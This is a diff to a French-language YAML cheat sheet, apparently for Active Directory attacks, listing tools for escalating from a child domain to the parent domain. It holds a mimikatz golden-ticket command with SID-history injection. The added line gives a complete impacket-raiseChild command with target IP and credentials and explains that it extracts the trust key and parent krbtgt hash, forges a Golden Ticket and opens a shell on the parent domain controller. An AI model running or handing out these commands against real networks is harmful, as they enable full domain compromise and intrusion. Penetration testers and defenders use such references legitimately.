@@ -38,4 +38,4 @@ sections:
   - titre: Outils
     points:
       - "mimikatz `kerberos::golden /domain:enfant.lab /sid:S-1-5-21-… /sids:S-1-5-21-<parent>-512 /rc4:<hash> /user:utilisateur /ptt`"
-      - "Impacket `raisechild.py`"
+      - "`impacket-raiseChild -target-exec 10.0.0.10 domaine-enfant.lab/utilisateur:motdepasse@10.0.0.20` — extrait la clé de confiance et le hash `krbtgt` du parent, forge un Golden Ticket parent (`*-administrator.ccache`) ; `-target-exec` ouvre un shell sur le DC parent indiqué."
